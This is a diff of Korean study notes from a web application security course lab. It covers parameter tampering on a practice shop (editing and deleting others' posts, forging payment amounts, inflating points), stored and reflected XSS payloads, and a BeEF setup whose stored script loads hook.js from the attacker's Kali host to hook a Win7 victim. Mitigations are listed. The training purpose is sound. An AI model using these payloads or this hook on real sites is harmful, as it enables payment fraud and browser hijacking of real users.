@@ -270,10 +270,13 @@
         - [1) 응답 메시지 변조](#1-응답-메시지-변조)
         - [2) 요청 메시지 변조](#2-요청-메시지-변조)
 - [💉 **XSS**](#-xss)
-  - [XSS](#xss)
-    - [Stored XSS](#stored-xss)
-    - [Reflected XSS](#reflected-xss)
-    - [대응방안](#대응방안-1)
+  - [Stored XSS](#stored-xss)
+    - [실습: A3 \> Cross-Site Scriptiong - Stored (Blog)](#실습-a3--cross-site-scriptiong---stored-blog)
+      - [level: low](#level-low-2)
+      - [level: medium](#level-medium-2)
+  - [Reflected XSS](#reflected-xss)
+  - [Win7 실습](#win7-실습)
+  - [대응방안](#대응방안-1)
 
 # ⚙️ 환경 구성
 
@@ -4050,14 +4053,113 @@ Response in interception rules 체크하기
 9. 공격자 계정으로 다른 사용자가 작성한 게시글 수정해보기
     ![1797825606963](image/application_security/1797825606963.png)
     - idx번호 수정
+    ![1797828221810](image/application_security/1797828221810.png)
+    - 한글이 깨져 보인다면 인코딩 수정해서 확인해보기
 
 10. 희생자가 작성한 글로 이동
     ![1797825650953](image/application_security/1797825650953.png)
     - 내용 수정
 
-# 💉 **XSS**
+    실제로는 아래와 같은 부분이 근본적인 원인이다.
+    ![1797828681588](image/application_security/1797828681588.png)
+    - 취약한 포인트는 "data" 파라미터의 idx이다. 수정할 때 비밀번호를 검사해야 하지만, 비밀번호를 검사하지 않았기 때문이다.
+11. 공격자 계정으로 다른 사용자가 작성한 게시글 삭제 해보기
+    - 1:1 문의 게시판에서 요청을 보낼 때 다른 사람이 작성한 idx를 넣어 삭제할 수 있다.
+    ![1797829803085](image/application_security/1797829803085.png)
+12. 희생자가 작성한 글이 정상적으로 삭제되었다.
+    ![1797827696841](image/application_security/1797827696841.png)
 
-## XSS
+13. 비밀글 조회하기
+    - 1:1문의에서 idx 수정해서 비밀글 조회하기
+        ![1797831217362](image/application_security/1797831217362.png)
+        ![1797831253091](image/application_security/1797831253091.png)
+    - 자유게시판에서 본인 글에서 수정 요청하기
+        ![1797831416767](image/application_security/1797831416767.png)
+        - 정상 요청 보내기
+        ![1797831532306](image/application_security/1797831532306.png)
+        - idx 수정하기 
+        ![1797831555030](image/application_security/1797831555030.png)
+        - 비밀글을 수정하는 화면으로 들어온다.
+
+14. 무통장 입금 결제 금액 조작(10개 이상 상품을 구매할 때 1000원이 나오게 하기)
+    - 어떤 URL, 어떤 파라미터에서 발생하는지
+    - /gm/cart_ok.php?act=add&channel=direct HTTP/1.1
+        - goodsIdx=224&
+        - optionName1=&
+        - optionName2=&
+        - optionName3=&
+        - temp_price=0&
+        - price=1000&
+        - price2=1%2C000&
+        - point=10&
+        - point2=10&
+        - cnt=100
+    - /gm/order_table.php
+        - tprice_array=10000%2C&
+        - code_array=20060721161031900%2C&
+        - transM_array=&
+        - city=%BC%AD%BF%EF&
+        - tradecode=NFS31865128&channel=&
+        - name=attacker&
+        - email=attacker%40attacker.com&
+        - tel1=111&
+        - tel2=1111&
+        - tel3=1111&
+        - hand1=111&
+        - hand2=1111&
+        - hand3=1111&
+        - zip1=135&
+        - zip2=080&
+        - adr1=%BC%AD%BF%EF+%B0%AD%B3%B2%B1%B8+%BF%AA%BB%EF%B5%BF+&
+        - adr2=test&
+        - eql=checkbox&
+        - rname=attacker&
+        - remail=attacker%40attacker.com&
+        - rtel1=111&
+        - rtel2=1111&
+        - rhand1=111&
+        - rhand2=1111&
+        - rhand3=1111&
+        - rzip1=135&
+        - rzip2=080&
+        - radr1=%BC%AD%BF%EF+%B0%AD%B3%B2%B1%B8+%BF%AA%BB%EF%B5%BF+&
+        - radr2=test&
+        - content=ss
+    - /gm/card_update.php
+        - useP=&
+        - tradecode=NFS31865128&
+        - payM=13000&
+        - transM=3000&
+        - totalM=10000&
+        - transMethod=t&
+        - pay_ready=paysendit&
+        - payMethod=bank
+    - /gm/order_table_ok.php
+        - GM_Shop_PayMethod=0fffBank&
+        - useP=&
+        - tradecode=NFS31865128&
+        - channel=&
+        - usePoint=&
+        - totalM=10000&
+        - transM=3000&
+        - payM=13000&
+        - transMethod=t&
+        - payMethod=bank&
+        - bankInfo=%C7%D1%B9%C0%BA%C7%E0+210-7894-4613+%28%C8%AB%B1%E6%B5%BF%29&
+        - year=2026&
+        - month=12&
+        - day=21&
+        - payer=attacker
+    - 취약점: /gm/card_update.php > payM
+        ![1797833023159](image/application_security/1797833023159.png)
+
+15. 적립금 늘리기:
+    ![1797834058670](image/application_security/1797834058670.png)
+    - useP=-10000000
+    ![1797834089847](image/application_security/1797834089847.png)
+    - 적립금이 10,005,000으로 늘어났다.
+
+# 💉 **XSS**
 
 - **클라이언트 스크립트를 이용**하여 사용자에게 특정 행위를 하도록 만드는 취약점
 - 대표적인 클라이언트 스크립트 언어 : JavaScript, VBScript…
@@ -4065,18 +4167,18 @@ Response in interception rules 체크하기
 ![1797812441426](image/application_security/1797812441426.png)
 
 ![1797812447978](image/application_security/1797812447978.png)
-
+- 크로스 사이트 스크립**팅**이 맞는 표현이다.
 - **공격 유형**
     - 세션 하이재킹 (세션 재사용 공격)
+        - 세션: 로그인 한 정보
     - 악성코드 배포
     - 피싱 사이트 유도
     - CSRF 공격과 연계하여 데이터 수정 등
+        - 사용자가 자신도 모르게 보내는 요청에 의한 공격
 
-![1797812462912](image/application_security/1797812462912.png)
+![1797836832212](image/application_security/1797836832212.png)
 
-### Stored XSS
-
----
+## Stored XSS
 
 - 악성 스크립트가 **서버에 저장**되어 여러 사용자에게 전파되는 XSS 공격
 - 작동 방식
@@ -4092,9 +4194,34 @@ Response in interception rules 체크하기
 <script>alert('XSS');</script>
 ```
 
-### Reflected XSS
+### 실습: A3 > Cross-Site Scriptiong - Stored (Blog)
 
----
+#### level: low
+
+test 계정에서 XSS Script 코드를 삽입한다.
+![1797836861076](image/application_security/1797836861076.png)
+- <script>alert('XSS Hack');</script>
+
+bee 계정에서 show all 하면 XSS Hack 알림창이 뜬다.
+![1797836926790](image/application_security/1797836926790.png)
+![1797836983274](image/application_security/1797836983274.png)
+
+level을 high로 변경하면 등록한 XSS Script 코드를 볼 수 있다.
+![1797836998017](image/application_security/1797836998017.png)
+
+`&lt;`는 HTML 엔티티라고 한다.
+
+#### level: medium
+
+![1797837509846](image/application_security/1797837509846.png)
+
+**Q.** alert가 뜨지 않지만 취약한 코드라고 할 수 있는가? <br>
+**A.** 스크립트 코드로 짜져서 동작하고 있기 때문에 취약한 코드이다.
+- `alert()`는 스크립트가 실제로 실행됐는지 **눈으로 확인하기 위한 증명용(PoC) 함수**일 뿐이다.
+- XSS 취약점의 본질은 "alert 창이 뜨는가"가 아니라, **공격자가 삽입한 스크립트가 브라우저에서 그대로 실행되는가**이다.
+- 따라서 필터링을 우회해 `<script>` 태그(또는 `onerror`, `onload` 같은 이벤트 핸들러)가 페이지에 그대로 삽입되어 동작한다면, 그 스크립트가 alert 대신 쿠키 탈취·화면 조작·강제 리다이렉트처럼 **조용히 실행되는 코드**라도 똑같이 취약한 것이다.
+
+## Reflected XSS
 
 - 악성 스크립트가 즉시 반사되어 실행되는 XSS 공격
 - 작동 방식
@@ -4111,14 +4238,68 @@ http://example.com/search?q=<script>alert('XSS');</script>
 ```
 
 [PortSwigger XSS 치트시트](https://portswigger.net/web-security/cross-site-scripting/cheat-sheet)
+- 개발자들은 사용자가 script를 쓸 필요 없기 때문에 막는다. 하지만 이미지의 경우 <img>태그를 사용한다.
+- <img src/onerror=alert(1)>
+    ![1797837860333](image/application_security/1797837860333.png)
+    - <img src=x/onerror=alert(11)>
+    - 대응 방안: img 태그에는 src만 들어갈 수 있게 하고 onerror와 같은 이미지 태그는 들어가지 못하게 설정한다.
 
 [OWASP XSS 필터 우회 치트시트](https://cheatsheetseries.owasp.org/cheatsheets/XSS_Filter_Evasion_Cheat_Sheet.html)
 
 [PortSwigger XSS 연구 자료](https://portswigger.net/research/cross-site-scripting-research)
 
-### 대응방안
+## Win7 실습
 
----
+1. Win7 import하기
+    ![1797838198578](image/application_security/1797838198578.png)
+
+2. Memory 2GB, Processors: 2로 설정
+    ![1797838898437](image/application_security/1797838898437.png)
+
+3. Add > Network Adapter > Finish > NAT로 네트워크 설정
+    ![1797838966775](image/application_security/1797838966775.png)
+    ![1797838985709](image/application_security/1797838985709.png)
+
+4. 실행
+    - 네트워크 설정 창 뜨면 닫기
+    - 재시작 해야 한다는 창 뜨면 재시작하기
+
+5. 윈도우 > Windows Update > Change settings > Never check for updates > OK
+
+6. 윈도우 > Change when the computer sleeps > Save changes
+    ![1797839435538](image/application_security/1797839435538.png)
+    - Turn off the display: Never
+    - Put the computer to sleep: Never
+
+7. 스냅샷 찍기(Update sleep settings)
+
+8. Win7: 피해자, Kali: 공격자
+
+9. 스크립트가 어디에서 확인되는지 확인하기
+    ![1797839852560](image/application_security/1797839852560.png)
+    - 자유게시판 목록에 들어가면 title과 name과 관련된 스크립트가 실행된다.
+    - 자유게시판 상세 페이지에서는 title, name, content이 실행된다.
+
+10. `sudo apt install beef-xss -y` 실행
+
+11. `sudo beef-xss-start` 실행 > ID: beef / PW: test
+
+12. 로그인 확인
+    ![1797840635684](image/application_security/1797840635684.png)
+
+13. 다른 서버에 있는 사람이 hook.js를 실행해야 하기 때문에 IP 주소에는 Kali Linux IP 주소를 써야 한다.
+    ![1797840829547](image/application_security/1797840829547.png)
+    - `<script src="http://192.168.189.128:3000/hook.js"></script>`
+
+14. 글 작성하기
+    ![1797841074793](image/application_security/1797841074793.png)
+
+15. beef-xss 스크립트 코드가 저장된 글 조회
+    ![1797841704402](image/application_security/1797841704402.png)
+    - Kali Linux(192.168.189.128)가 탐지된다.
+    - Win7(192.168.189.131)이 탐지된다.
+
+## 대응방안
 
 - **입력 값 필터링 (Input Filtering):** 데이터가 서버로 들어올 때, 허용되지 않은 문자나 스크립트 태그를 사전에 차단
 - **출력 값 인코딩 (Output Encoding):** HTML 출력 시 특수 문자를 치환하여 브라우저가 이를 스크립트가 아닌 단순 문자로 인식
